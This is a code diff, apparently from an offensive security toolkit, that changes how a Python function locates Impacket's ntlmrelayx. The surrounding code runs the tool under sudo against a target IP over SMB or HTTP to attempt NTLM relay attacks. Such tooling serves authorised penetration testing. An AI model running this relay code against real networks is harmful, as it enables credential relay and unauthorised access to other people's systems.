@@ -36,6 +36,7 @@ import json
 import time
 import threading
 import subprocess
+import shutil
 from datetime import datetime
 
 sys.path.append(os.path.abspath(os.path.join(__file__, "..", "..", "..")))
@@ -324,22 +325,17 @@ def _attempt_relay(target_ip, service):
         relay_attempts += 1
         status_msg = f"Relaying to {target_ip}..."
 
-    # Use ntlmrelayx if available, otherwise log attempt
-    ntlmrelayx = "/usr/bin/ntlmrelayx.py"
-    impacket_relay = "/usr/local/bin/ntlmrelayx.py"
+    # Resolve ntlmrelayx. Debian ships it only under the impacket examples dir
+    # (run via python3), not as impacket-ntlmrelayx on PATH.
+    from payloads._impacket_helper import resolve_impacket
+    relay_cmd = resolve_impacket("ntlmrelayx")
 
-    relay_bin = None
-    for path in (ntlmrelayx, impacket_relay):
-        if os.path.isfile(path):
-            relay_bin = path
-            break
-
-    if relay_bin:
+    if relay_cmd:
         try:
             proto = "smb" if service == "SMB" else "http"
             target_url = f"{proto}://{target_ip}"
             result = subprocess.run(
-                ["sudo", "python3", relay_bin, "-t", target_url, "-smb2support"],
+                ["sudo"] + relay_cmd + ["-t", target_url, "-smb2support"],
                 capture_output=True, text=True, timeout=30,
             )
             if "success" in result.stdout.lower():
